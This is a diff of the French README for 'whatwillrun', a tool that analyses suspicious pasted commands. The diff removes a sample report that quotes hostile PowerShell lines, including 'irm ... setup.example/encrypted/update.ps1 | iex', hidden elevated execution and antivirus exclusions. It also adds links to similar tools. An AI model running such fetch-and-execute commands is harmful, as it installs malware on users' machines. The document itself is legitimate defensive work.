@@ -70,51 +70,7 @@ Pas vérifié
 
 Avec une commande douteuse, tapez `whatwillrun` tout seul, puis collez la commande quand il la demande. De cette façon, rien de ce qu'elle contient n'atteint votre terminal. Si vous oubliez les guillemets, votre terminal lance ce qui suit le `|`.
 
-<details>
-<summary>À quoi ressemble un STOP : la réponse entière à la commande de l'animation</summary>
-
-```text
-STOP. Ne lancez pas ça.
-
-Ce qui va s'exécuter
-   1. votre commande
-   2.   ps (script PowerShell)                       824 o
-        https://setup.example/ps
-   3.     script PowerShell caché à l'intérieur      185 o
-   4.       update.ps1 (script PowerShell)           en administrateur, dans une fenêtre cachée, 848 o
-            https://setup.example/encrypted/update.ps1
-   5.         script PowerShell caché à l'intérieur  522 o
-   6.           7za.exe (programme)                  102 o, inconnu de VirusTotal
-                https://setup.example/encrypted/7za.exe
-   7.           1.exe (programme)                    214 o, inconnu de VirusTotal, dans 1.zip
-                https://setup.example/encrypted/1.zip
-
-Pourquoi
-  - contient du code chiffré, avec sa clé, qui est déchiffré puis lancé (étape 2, ligne 1)
-      Start-Process powershell -Verb RunAs -WindowStyle Hidden -ArgumentList '-NoProfile', '-Command', 'irm -Uri "https://setup.example/encrypted/update.ps1" -UserAg…
-  - demande à l'antivirus d'ignorer un dossier, puis lance un programme depuis ce dossier (étape 5, ligne 8)
-      C:\Users\user\AppData\Local\Temp\svc_<?>\7za.exe
-  - se lance dans une fenêtre cachée (étape 3, ligne 1)
-      irm -Uri "https://setup.example/encrypted/update.ps1" -UserAgent "ai powershell" | iex
-  - ouvre une archive dont le mot de passe est dans le script, ce qui aveugle l'antivirus (étape 5, ligne 8)
-      https://setup.example/encrypted/1.zip (1)
-
-Bon à savoir
-  - demande les droits d'administrateur (étape 3, ligne 1)
-      irm -Uri "https://setup.example/encrypted/update.ps1" -UserAgent "ai powershell" | iex
-
-D'où ça vient
-  - setup.example
-
-Pas vérifié
-  - 6. 7za.exe : je ne l'ai ni ouvert ni lancé, et rien ne garantit ce qu'il contient : https://www.virustotal.com/gui/file/49b33cab77937532fd45e7ad1f43b30522bd249b12bd7206c0f6377416ba4dbe
-  - 7. 1.exe : l'archive est protégée, ou d'un genre que je n'ouvre pas
-
-À faire
-  Fermez la page qui vous a donné ça. Déjà lancé ? Tapez : whatwillrun --infected
-```
-
-</details>
+Pour voir à quoi ressemble un STOP, lisez [la réponse entière à la commande de l'animation](docs/answer.fr.md).
 
 L'outil accepte aussi une adresse, un projet GitHub ou un fichier :
 
@@ -152,6 +108,8 @@ Les antivirus accusent souvent des outils honnêtes. `--deep` regarde si les gra
 ```sh
 whatwillrun --deep SpecterOps/SharpHound
 ```
+
+Il faut une [clé VirusTotal](#clés-facultatives) : sans sa réponse, un STOP reste un STOP.
 
 Si tout cela explique l'alerte, le STOP devient À VÉRIFIER, avec l'explication. Il ne devient jamais RIEN TROUVÉ. Ce qui est écrit dans un script, comme un antivirus coupé ou des mots de passe volés, n'est jamais excusé, quel que soit son auteur. Une signature valide ou un bac à sable qui dit « inoffensif » ne comptent pas non plus en sa faveur, parce que j'ai mesuré que des malwares les ont aussi.
 
@@ -246,7 +204,16 @@ Le dépôt est aussi un plugin. Il demande à Claude de contrôler une commande 
 
 ## Projets voisins
 
-J'ai cherché un outil qui accepte n'importe quelle commande et la suive jusqu'au bout, et je ne l'ai pas trouvé. Ceux-ci font un travail proche :
+D'autres outils protègent des mêmes commandes :
+
+- [tirith](https://github.com/sheeki03/tirith) s'installe dans votre terminal et bloque une commande dangereuse quand vous la tapez ou la collez.
+- [vet](https://github.com/vet-run/vet) montre ce qui a changé dans un script depuis la dernière fois, le passe dans un linter, puis demande avant de le lancer.
+- [soothsay](https://github.com/rijuld/soothsay) dit en anglais simple ce que ferait un script shell, suit les scripts qu'il télécharge, jusqu'à trois niveaux, et peut arrêter un agent.
+- [safe](https://github.com/forloopcodes/safe) donne à un installateur une note de risque d'après son code, les failles connues et la réputation de son site.
+
+J'ai écrit whatwillrun parce que je voulais PowerShell en plus du shell, les scripts chiffrés ouverts, la chaîne suivie jusqu'aux programmes, et les erreurs publiées avec les résultats. Contrairement à vet, soothsay et safe, il ne lance jamais la commande à votre place, même après un contrôle.
+
+Ceux-ci regardent autre chose :
 
 - [GuardDog](https://github.com/DataDog/guarddog) regarde dans les paquets PyPI et npm.
 - [SkillSpector](https://github.com/NVIDIA/SkillSpector), [agent-scan](https://github.com/snyk/agent-scan), [skill-scanner](https://github.com/cisco-ai-defense/skill-scanner) et [repo-forensics](https://github.com/alexgreensh/repo-forensics) lisent les skills d'agents et les serveurs MCP.
